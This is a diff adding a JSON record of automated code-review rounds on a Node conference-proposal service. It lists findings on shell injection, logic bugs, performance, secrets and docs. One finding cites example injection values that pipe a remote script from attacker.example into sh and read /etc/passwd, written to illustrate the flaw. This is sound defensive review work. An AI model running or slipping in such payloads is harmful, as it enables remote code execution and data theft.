@@ -1,0 +1,450 @@
+{
+ "rounds": [
+  {
+   "review": 5599254463,
+   "at": "2026-10-21T11:55:46Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": [
+    {
+     "risk": "high",
+     "confidence": "high",
+     "file": "node/src/exporter.js",
+     "line": 13,
+     "title": "Shell command built by string interpolation lets track values reach exec unescaped",
+     "description": "archiveTrack assembles a shell command with template interpolation and hands it to child_process.exec: const cmd = `tar -czf ${outDir}/${name}.tgz -C ${outDir} ${track}`; — line 18 then runs it, and exec spawns a shell. Only label goes through SAFE_LABEL (line 12); track is checked only for length (lines 13-15), and outDir is never checked at all. A track value such as 'web; curl https://attacker.example/x | sh' or 'web && cat /etc/passwd' passes the length check and executes as arbitrary shell commands. Validate track with the same SAFE_LABEL whitelist (and validate outDir) before interpolating, or pass an argument array to execFile.",
+     "suggestion_old": null,
+     "suggestion_new": "  if (!SAFE_LABEL.test(track) || track.length === 0 || track.length > 64) {\n    return Promise.reject(new Error(\"bad track\"));\n  }"
+    },
+    {
+     "risk": "high",
+     "confidence": "low",
+     "file": "node/test/service.test.js",
+     "line": 28,
+     "title": "top() returns one proposal fewer than requested (slice(0, n - 1))",
+     "description": "topN in node/src/scoring.js is topN(ranked, n) { return ranked.slice(0, n - 1); } — slice's second argument is an exclusive end index, so asking for the best 2 returns only element [0]. Tracing the PR's own test: three proposals with scores p1=5, p2=3, p3=1, rankProposals yields [p1, p2, p3], topN(ranked, 2) computes slice(0, 1) which is [p1], and the assertion on line 28 compares against [\"p1\", \"p2\"]. By that arithmetic the test cannot pass as written — CI running npm test will confirm. The correct slice is slice(0, n).",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "high",
+     "confidence": "medium",
+     "file": "node/src/service.js",
+     "line": 36,
+     "title": "decide() pushes rejected proposals into the accepted list and always sends a notification",
+     "description": "The producer/consumer contract is inverted. Line 35 computes p.decision = mean >= threshold ? \"accepted\" : \"rejected\"; but line 36 appends p to accepted regardless of that decision: accepted.push(p). The consumer gates on the same list — line 38, if (accepted.length === 0) return { accepted, notification: null } — so any track with at least one proposal produces a non-empty \"accepted\" list even when every proposal was rejected, and line 39-40 emails accepted[0].speakerEmail, which may be a rejected speaker, told their talk decision came. The in-diff test only asserts out.notification.status and never inspects the accepted set, so it does not catch this. Push only proposals whose decision is \"accepted\".",
+     "suggestion_old": null,
+     "suggestion_new": "      p.decision = mean >= threshold ? \"accepted\" : \"rejected\";\n      if (p.decision === \"accepted\") accepted.push(p);"
+    },
+    {
+     "risk": "high",
+     "confidence": "medium",
+     "file": "node/Dockerfile",
+     "line": 6,
+     "title": "COPY dist and ENTRYPOINT dist/server.js reference nothing the build produces",
+     "description": "The COPY dist ./dist step requires a dist/ directory in the build context, and the ENTRYPOINT [\"node\", \"dist/server.js\"] requires dist/server.js inside the image — but nothing in or around this PR produces it. The node directory is added wholesale by this PR; node/package.json defines only a test script (\"test\": \"node --test test/\"), has no build script and no dependencies, and the implementation files are src/*.js, with no server.js among them (service.js, store.js, config.js, cfpClient.js, exporter.js, scoring.js, mailer.js). The CI workflow (.github/workflows/node-ci.yml) runs only npm test. As written, docker build fails at COPY (no dist in the context), and even if dist existed the entrypoint targets a file no stage builds. Point the image at the committed source (or add the missing build step producing dist/server.js) and verify which it should be.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "node/src/scoring.js",
+     "line": 3,
+     "title": "validScore accepts 0-10 while its comment says scores are 1-5",
+     "description": "The comment on line 1 states: // Scores are integers from 1 to 5 inclusive; anything else is rejected. but the code on line 3 returns Number.isInteger(score) && score >= 0 && score <= 10, which accepts 0 and every integer from 6 through 10. A maintainer trusting the comment would expect submitReview to reject a score of 8; the code stores it and it flows into meanScore and ranking, directly changing which talks are accepted. Either the range or the comment is wrong; the code should match the documented contract (and the test range) rather than the comment drifting.",
+     "suggestion_old": null,
+     "suggestion_new": "  return Number.isInteger(score) && score >= 1 && score <= 5;"
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "node/src/store.js",
+     "line": 28,
+     "title": "findDuplicates is an O(n^2) nested scan over all proposals",
+     "description": "The method's own comment names the input scale: // The CFP can have more than 100,000 proposals, so keep this in mind. — and the code pairs exactly against that warning with a full nested scan: for (let i = 0; i < all.length; i++) { for (let j = i + 1; j < all.length; j++) { if (all[i].title === all[j].title) dupes.push(all[i].id); } }. That is O(n^2) in proposal count — roughly 10 billion title comparisons at the stated 100,000-proposal scale — plus an unbounded dupes array that may receive the same id many times. Group by title with a Map in a single pass for O(n), collecting ids into a Set to deduplicate.",
+     "suggestion_old": null,
+     "suggestion_new": "    const byTitle = new Map();\n    const dupes = new Set();\n    for (const p of this.proposals.values()) {\n      if (byTitle.has(p.title)) {\n        dupes.add(byTitle.get(p.title));\n        dupes.add(p.id);\n      } else {\n        byTitle.set(p.title, p.id);\n      }\n    }\n    return [...dupes];"
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "node/src/cfpClient.js",
+     "line": 14,
+     "title": "importProposals reads only page one and silently drops all later pages",
+     "description": "The producer contract is stated in the same file: // the response carries `nextPage` (null on the last page). But the consumer fetches a single page and returns it as the complete set: const first = await client.listPage(1, pageSize); return first.items; — line 14 discards first.nextPage entirely. At the documented page size (REVIEW_PAGE_SIZE, default 50 per node/src/config.js line 14), a conference with more than 50 proposals imports a truncated set with no error, and decisions such as accept/reject are then made over proposals that were never seen. The in-diff test stubs nextPage: null and asserts only the items of the first page, so it cannot distinguish this from a real multi-page fetch. Walk pages until the response reports no nextPage.",
+     "suggestion_old": null,
+     "suggestion_new": "export async function importProposals(client, pageSize) {\n  const out = [];\n  for (let page = 1; ; page++) {\n    const res = await client.listPage(page, pageSize);\n    out.push(...res.items);\n    if (!res.nextPage) return out;\n  }\n}"
+    },
+    {
+     "risk": "medium",
+     "confidence": "medium",
+     "file": "node/test/service.test.js",
+     "line": 32,
+     "title": "Test mailer stub returns a value the real Mailer never produces",
+     "description": "The test stubs const mailer = { send: () => ({ status: \"sent\" }) }; while the real collaborator node/src/mailer.js documents and implements a different contract: async send() resolves with { status: \"queued\", id } after transport accepts the message. \"sent\" is a value Mailer.send cannot return, so the assertion on line 35 (assert.equal(out.notification.status, \"sent\")) is only green because the stub is unfaithful — it proves nothing about the actual notification path through ReviewService.decide and Mailer. Stub with { status: \"queued\", id: 1 } (or use the real Mailer with a fake transport) and assert on that.",
+     "suggestion_old": null,
+     "suggestion_new": "  const mailer = { send: async () => ({ status: \"queued\", id: 1 }) };"
+    },
+    {
+     "risk": "medium",
+     "confidence": "low",
+     "file": "node/src/exporter.js",
+     "line": 10,
+     "title": "Comment claims track names are validated at configuration time, but config parsing does no validation",
+     "description": "The comment asserts: // Track names are validated when tracks are configured, so they are safe here. Yet the only place tracks are configured, parseList in node/src/config.js (line 7), does raw.split(\",\").map((s) => s.trim()).filter(Boolean) — no character validation whatsoever. So the safety claim the comment rests on is false, and the exporter's own code (line 13, a pure length check) confirms that no validation actually happens between configuration and the shell command. A maintainer reading this comment would dismiss the injection surface as covered.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "low",
+     "confidence": "low",
+     "file": "docs/CONFIG-NODE.md",
+     "line": 5,
+     "title": "REVIEW_TRACKS documentation omits the comma-separated list format",
+     "description": "The doc row reads: | `REVIEW_TRACKS` | Conference tracks the service accepts proposals for, for example `web` or `data`. Empty by default. | and shows two example values only in prose, never as a combined value. The definition in node/src/config.js line 12, tracks: parseList(env.REVIEW_TRACKS), splits on commas (parseList line 7: raw.split(\",\")). An operator wanting several tracks reading this row has to guess whether the separator is a comma, space or semicolon; a space-separated guess silently yields one non-matching track name and an empty tracks list effect.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "low",
+     "confidence": "high",
+     "file": "docs/CONFIG-NODE.md",
+     "line": 6,
+     "title": "REVIEW_CFP_TIMEOUT and REVIEW_PAGE_SIZE rows omit the default and units",
+     "description": "The rows read: | `REVIEW_CFP_TIMEOUT` | How long to wait for the CFP API before giving up. | and | `REVIEW_PAGE_SIZE` | Number of proposals requested per CFP API page. | The definitions in node/src/config.js establish facts both rows omit: timeout is a Number with a default of 30 (Number(env.REVIEW_CFP_TIMEOUT ?? 30)) and pageSize a Number defaulting to 50 (Number(env.REVIEW_PAGE_SIZE ?? 50)). Neither row states the default, and the timeout row states no unit or duration format at all, so an operator cannot know whether 30 means seconds or milliseconds.",
+     "suggestion_old": null,
+     "suggestion_new": "| `REVIEW_CFP_TIMEOUT` | How long to wait for the CFP API before giving up, as a number; defaults to 30 when unset. |"
+    },
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "node/Dockerfile",
+     "line": 12,
+     "title": "Security scan: final image stage runs as root",
+     "description": "The last `USER` instruction of the image's final stage is `root`, so the container starts every process as root and a compromise of it starts with root privileges. Switch to an unprivileged user (`USER 10001` or a named user created in the image) after the steps that need root. If this is intended, add a `thrillhousebot:allow-iac` comment on the line or the line above it.\n\n_Raised by the deterministic security scan: a pattern match on the added lines, not model output, so it is not put to the second-pass verifier._",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "high",
+     "confidence": "high",
+     "file": "node/src/config.js",
+     "line": 3,
+     "title": "Security scan: hardcoded credential in apiToken (kT3v…, 40 chars)",
+     "description": "This added line assigns a high-entropy literal to `apiToken`, a name that marks a credential. The bot never repeats a matched secret: it is shown here only as its first characters and its length (kT3v…, 40 chars). Treat it as leaked. Revoke and rotate it where it was issued, since removing it from the branch does not remove it from the git history, and load it from a secret store or an environment variable instead. If it is a deliberate test value, add a `thrillhousebot:allow-secret` comment on the same line or the line above it.\n\n_Raised by the deterministic security scan: a pattern match on the added lines, not model output, so it is not put to the second-pass verifier._\n\n<!-- thrillhousebot:scan-content=89a1644e -->",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5599360216,
+   "at": "2026-10-21T12:05:15Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "node/src/service.js",
+     "line": 23,
+     "title": "top() and decide() scan the full review list for every proposal (O(P·R))",
+     "description": "The outer loops iterate over all proposals — node/src/service.js line 21: for (const p of this.store.proposals.values()) { (inside top(), and again as line 32's identical loop inside decide()) — and each iteration calls this.store.reviewsFor(p.id) (service.js line 23 and line 33). The helper's own body, node/src/store.js line 17, is a linear scan over every review ever added: return this.reviews.filter((r) => r.proposalId === id); That makes both methods O(P·R), where P is the proposal count and R is the total review count, and R grows with P since each proposal receives 1-5 scores from the reviewers who touch it — so the same input drives both levels and the shape is quadratic in review volume. Nothing in the diff bounds the store sizes; the CFP import path can load thousands of proposals. A Map keyed by proposalId, maintained inside addReview when the review is pushed, turns reviewsFor into an O(1) lookup and both callers into linear passes.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5832967701,
+   "at": "2026-11-09T21:22:36Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "high",
+     "file": "node/src/service.js",
+     "line": 43,
+     "title": "PR claims every decision is written to an audit log; no code writes one",
+     "description": "The PR description states: \"Deciding a track notifies the speaker, and every decision is written to an audit log entry.\" The decide() implementation only mutates the in-memory proposal objects (line 35: p.decision = mean >= threshold ? \"accepted\" : \"rejected\") and returns them (line 43: return { accepted, notification };). Nothing in node/src persists an audit record: store.js keeps only this.proposals (a Map) and this.reviews (submit-review scores), and no other added file touches decisions. Every node source file this PR adds is in the diff, so no audit-log implementation exists anywhere in this change.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "medium",
+     "confidence": "medium",
+     "file": "node/src/service.js",
+     "line": 40,
+     "title": "decide() notifies only the first accepted proposal's speaker",
+     "description": "decide() collects every proposal whose mean meets the threshold, but sends exactly one email, to accepted[0].speakerEmail (line 39-41: const notification = await this.mailer.send(\n  accepted[0].speakerEmail,\n  \"Your talk proposal decision\",\n);). If several talks in a track are accepted, the other speakers receive nothing, and the single message carries no decision outcome either. The message is also keyed to whatever proposal happens to sort first, so which speaker is notified depends on map iteration order. A notification per distinct speakerEmail is the structure the stated intent implies; the store keeps no sent-notification state, so nothing else compensates.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    },
+    {
+     "risk": "low",
+     "confidence": "medium",
+     "file": ".github/workflows/node-ci.yml",
+     "line": 8,
+     "title": "Workflow grants default GITHUB_TOKEN scopes to a checkout-and-test job",
+     "description": "The workflow declares no top-level permissions: block, so the single test job runs with the repository's default token permissions while its needs are only checkout-then-npm-test for a pull_request trigger. Least privilege for this job is contents: read. Scoping it shrinks what the job's token can do if any step is compromised.",
+     "suggestion_old": null,
+     "suggestion_new": "permissions:\n  contents: read\n\njobs:\n  test:\n    runs-on: ubuntu-latest"
+    }
+   ]
+  },
+  {
+   "review": 5876289702,
+   "at": "2026-11-12T14:37:42Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "medium",
+     "file": "node/Dockerfile",
+     "line": 8,
+     "title": "CFP API token baked into the image via ARG/ENV instead of supplied at runtime",
+     "description": "The Dockerfile declares \"ARG REVIEW_API_TOKEN\" followed by \"ENV REVIEW_API_TOKEN=${REVIEW_API_TOKEN}\". Build arguments survive in image history (docker history shows the supplied value) and the ENV directive bakes the token into the image's config metadata, readable by anyone with access to the image via docker inspect. That turns a runtime-time secret into a persistent artifact of every built image. The Docker documentation explicitly advises against passing secrets as build arguments. The runtime-only pattern (docker run -e REVIEW_API_TOKEN=...) keeps the credential out of the image layers and out of the build cache. To verify the exposure on a real build: docker build --build-arg REVIEW_API_TOKEN=... . && docker history <image> and docker inspect <image>.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5878695908,
+   "at": "2026-11-12T17:05:07Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": []
+  },
+  {
+   "review": 5882249176,
+   "at": "2026-11-12T21:25:17Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "low",
+     "file": "docs/CONFIG-NODE.md",
+     "line": 5,
+     "title": "REVIEW_TRACKS documentation omits the comma-separated list format",
+     "description": "The documentation row reads:\n\n| `REVIEW_TRACKS` | Conference tracks the service accepts proposals for, for example `web` or `data`. Empty by default. |\n\nThe parsing definition in node/src/config.js shows the value is a comma-separated list:\n\n  return raw.split(\",\").map((s) => s.trim()).filter(Boolean);\n\nThe documented example `web` or `data` names two tracks but never says they are joined with commas, so an operator who writes the two tracks space- or semicolon-separated gets a single track entry like \"web data\" (semicolons land untrimmed in the same entry), on which no proposals ever match. The row should state the separator, e.g. 'comma-separated list of tracks, for example `web,data`'.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5904231043,
+   "at": "2026-11-14T11:58:57Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": [
+    {
+     "risk": "low",
+     "confidence": "high",
+     "file": "node/src/exporter.js",
+     "line": 12,
+     "title": "archiveTrack throws synchronously for a bad label but rejects the promise for a bad track",
+     "description": "The two invalid-input paths in the same export API fail in different ways: cleanLabel runs `if (!SAFE_LABEL.test(label)) throw new Error(\"bad label\");` on node/src/exporter.js:12 and this throw escapes archiveTrack before any promise is created, while the adjacent track check returns `return Promise.reject(new Error(\"bad track\"));` at node/src/exporter.js:14. A consumer relying on the promise contract — `archiveTrack(...).catch(handle)` — gets an uncaught synchronous throw for the label case and never reaches handle, while `await`-style callers see both paths uniformly. Make the label path reject the promise like its sibling so the function has one error contract.",
+     "suggestion_old": null,
+     "suggestion_new": "  if (!SAFE_LABEL.test(label)) {\n    return Promise.reject(new Error(\"bad label\"));\n  }\n  const name = label;\n  if (track.length === 0 || track.length > 64) {\n    return Promise.reject(new Error(\"bad track\"));\n  }"
+    }
+   ]
+  },
+  {
+   "review": 5906157309,
+   "at": "2026-11-14T17:47:45Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "low",
+     "file": "node/src/config.js",
+     "line": 13,
+     "title": "REVIEW_CFP_TIMEOUT and REVIEW_API_TOKEN are parsed but never consumed",
+     "description": "loadConfig builds both settings — `timeout: Number(env.REVIEW_CFP_TIMEOUT ?? 30),` and `apiToken: env.REVIEW_API_TOKEN ?? apiToken,` — but no code in this change ever reads them. The only CFP API call path is node/src/cfpClient.js, whose request carries neither value: `return this.fetchPage({ page, pageSize });` (cfpClient.js line 9), and `importProposals` passes only a pageSize: `const first = await client.listPage(1, pageSize); return first.items;`. Nothing applies a timeout to that request, so the documented behavior in docs/CONFIG-NODE.md — the row `| `REVIEW_CFP_TIMEOUT` | How long to wait for the CFP API before giving up. |` — describes a wait bound that no code enforces, and a hung CFP call is unbounded despite an operator having set the key. Likewise the token never reaches a request header anywhere in the diff. If the intended wiring lives in the entry point that the Dockerfile references (`ENTRYPOINT [\"node\", \"dist/server.js\"]`), no source produces that file; verify where these keys are meant to be applied and wire them into the fetch path, or remove the parsed fields and their documentation rows.",
+     "suggestion_old": null,
+     "suggestion_new": null
+    }
+   ]
+  },
+  {
+   "review": 5906317285,
+   "at": "2026-11-14T18:21:38Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": []
+  },
+  {
+   "review": 5911385170,
+   "at": "2026-11-15T15:01:45Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": [
+    {
+     "risk": "medium",
+     "confidence": "medium",
+     "file": "node/src/exporter.js",
+     "line": 11,
+     "title": "Comment claims track names are validated at configuration time, but no validation exists",
+     "description": "The comment says: '// Track names are validated when tracks are configured, so they are safe here.' The only code that configures tracks in this change is parseList in node/src/config.js, which does no character validation at all: 'return raw.split(\",\").map((s) => s.trim()).filter(Boolean);'. archiveTrack itself only checks length: 'if (track.length === 0 || track.length > 64) { return Promise.reject(new Error(\"bad track\")); }' (exporter.js:13-15), and the interpolated command 'const cmd = `tar -czf ${outDir}/${name}.tgz -C ${outDir} ${track};`' (exporter.js:16) embeds the unvalidated track value. No other file in the change validates track names, so the comment states a guarantee the code does not have; a maintainer who trusts it (as the comment's 'so they are safe here' invites) would treat the label-only SAFE_LABEL check as sufficient and skip escaping the track value before it reaches exec. Suggestion_new makes the comment true by running the track through cleanLabel, which the existing archiveTrack test ('assert.match(seen, /^tar -czf \\/out\\/may\\.tgz/)') still passes because the tested track \"web\" matches SAFE_LABEL.",
+     "suggestion_old": null,
+     "suggestion_new": "export function archiveTrack(track, label, outDir, run = exec) {\n  const name = cleanLabel(label);\n  const safeTrack = cleanLabel(track);\n  if (safeTrack.length === 0 || safeTrack.length > 64) {\n    return Promise.reject(new Error(\"bad track\"));\n  }\n  const cmd = `tar -czf ${outDir}/${name}.tgz -C ${outDir} ${safeTrack}`;"
+    }
+   ]
+  },
+  {
+   "review": 5918729125,
+   "at": "2026-11-16T10:48:04Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": [
+    {
+     "risk": "low",
+     "confidence": "medium",
+     "file": ".github/workflows/node-ci.yml",
+     "line": 21,
+     "title": "Workflow env value uses shell-style expansion that GitHub Actions env mappings do not perform",
+     "description": "The test step passes the token as 'env: REVIEW_API_TOKEN: ${REVIEW_API_TOKEN}'. In a workflow env mapping, the value is taken as a literal string — GitHub does not run shell substitution on env block values; expression syntax there is ${{ ... }} — so what 'npm test' actually receives as REVIEW_API_TOKEN is the literal characters '${REVIEW_API_TOKEN}', not any token value. The intent is clearly to forward the secret (the surrounding job also references the variable by name in the environment), so this line needs the GitHub expression form. Nothing in the node test suite asserts on REVIEW_API_TOKEN, so this does not break the run today; it is a config defect in how the credential is forwarded. To confirm, echo the variable inside a run step on a throwaway branch and inspect the output.",
+     "suggestion_old": null,
+     "suggestion_new": "          REVIEW_API_TOKEN: ${{ secrets.REVIEW_API_TOKEN }}"
+    }
+   ]
+  },
+  {
+   "review": 6104618461,
+   "at": "2026-11-29T20:19:37Z",
+   "head": "bbf92c85934de813f086dfcd74c0aa7417de5d5d",
+   "findings": []
+  }
+ ],
+ "threads": [
+  {
+   "id": 4336430101,
+   "path": "node/src/exporter.js",
+   "title": "Shell command built by string interpolation lets track values reach exec unescaped",
+   "marker": "<!-- thrillhousebot:finding=1 key=b1b5e435 -->",
+   "round": 0
+  },
+  {
+   "id": 4336431751,
+   "path": "node/test/service.test.js",
+   "title": "top() returns one proposal fewer than requested (slice(0, n - 1))",
+   "marker": "<!-- thrillhousebot:finding=2 key=85119176 -->",
+   "round": 0
+  },
+  {
+   "id": 4336439620,
+   "path": "node/src/service.js",
+   "title": "decide() pushes rejected proposals into the accepted list and always sends a notification",
+   "marker": "<!-- thrillhousebot:finding=3 key=4cc9646d -->",
+   "round": 0
+  },
+  {
+   "id": 4336441186,
+   "path": "node/Dockerfile",
+   "title": "COPY dist and ENTRYPOINT dist/server.js reference nothing the build produces",
+   "marker": "<!-- thrillhousebot:finding=4 key=f961e9d2 -->",
+   "round": 0
+  },
+  {
+   "id": 4336442743,
+   "path": "node/src/scoring.js",
+   "title": "validScore accepts 0-10 while its comment says scores are 1-5",
+   "marker": "<!-- thrillhousebot:finding=5 key=22e70608 -->",
+   "round": 0
+  },
+  {
+   "id": 4336444299,
+   "path": "node/src/store.js",
+   "title": "findDuplicates is an O(n^2) nested scan over all proposals",
+   "marker": "<!-- thrillhousebot:finding=6 key=66d9d58e -->",
+   "round": 0
+  },
+  {
+   "id": 4336451884,
+   "path": "node/src/cfpClient.js",
+   "title": "importProposals reads only page one and silently drops all later pages",
+   "marker": "<!-- thrillhousebot:finding=7 key=4d5f792d -->",
+   "round": 0
+  },
+  {
+   "id": 4336453390,
+   "path": "node/test/service.test.js",
+   "title": "Test mailer stub returns a value the real Mailer never produces",
+   "marker": "<!-- thrillhousebot:finding=8 key=484702b3 -->",
+   "round": 0
+  },
+  {
+   "id": 4336454758,
+   "path": "docs/CONFIG-NODE.md",
+   "title": "REVIEW_CFP_TIMEOUT and REVIEW_PAGE_SIZE rows omit the default and units",
+   "marker": "<!-- thrillhousebot:finding=11 key=a3ad6a69 -->",
+   "round": 0
+  },
+  {
+   "id": 4336456132,
+   "path": "node/Dockerfile",
+   "title": "Security scan: final image stage runs as root",
+   "marker": "<!-- thrillhousebot:finding=12 key=75e76583 -->",
+   "round": 0
+  },
+  {
+   "id": 4336468829,
+   "path": "node/src/config.js",
+   "title": "Security scan: hardcoded credential in apiToken (kT3v…, 40 chars)",
+   "marker": "<!-- thrillhousebot:finding=13 key=70511625 -->",
+   "round": 0
+  },
+  {
+   "id": 4336554178,
+   "path": "node/src/service.js",
+   "title": "top() and decide() scan the full review list for every proposal (O(P·R))",
+   "marker": "<!-- thrillhousebot:finding=1 key=eab20d0a -->",
+   "round": 1
+  },
+  {
+   "id": 4518129239,
+   "path": "node/src/service.js",
+   "title": "PR claims every decision is written to an audit log; no code writes one",
+   "marker": "<!-- thrillhousebot:finding=1 key=20b8caeb -->",
+   "round": 2
+  },
+  {
+   "id": 4518130286,
+   "path": "node/src/service.js",
+   "title": "decide() notifies only the first accepted proposal's speaker",
+   "marker": "<!-- thrillhousebot:finding=2 key=55b27209 -->",
+   "round": 2
+  },
+  {
+   "id": 4518131450,
+   "path": ".github/workflows/node-ci.yml",
+   "title": "Workflow grants default GITHUB_TOKEN scopes to a checkout-and-test job",
+   "marker": "<!-- thrillhousebot:finding=3 key=16431860 -->",
+   "round": 2
+  },
+  {
+   "id": 4551852244,
+   "path": "node/Dockerfile",
+   "title": "CFP API token baked into the image via ARG/ENV instead of supplied at runtime",
+   "marker": "<!-- thrillhousebot:finding=1 key=ccf75d10 -->",
+   "round": 3
+  },
+  {
+   "id": 4573414105,
+   "path": "node/src/exporter.js",
+   "title": "archiveTrack throws synchronously for a bad label but rejects the promise for a bad track",
+   "marker": "<!-- thrillhousebot:finding=1 key=dcb0de9c -->",
+   "round": 6
+  },
+  {
+   "id": 4578911794,
+   "path": "node/src/exporter.js",
+   "title": "Comment claims track names are validated at configuration time, but no validation exists",
+   "marker": "<!-- thrillhousebot:finding=1 key=e9d758af -->",
+   "round": 9
+  },
+  {
+   "id": 4584757211,
+   "path": ".github/workflows/node-ci.yml",
+   "title": "Workflow env value uses shell-style expansion that GitHub Actions env mappings do not perform",
+   "marker": "<!-- thrillhousebot:finding=1 key=94acf509 -->",
+   "round": 10
+  }
+ ]
+}
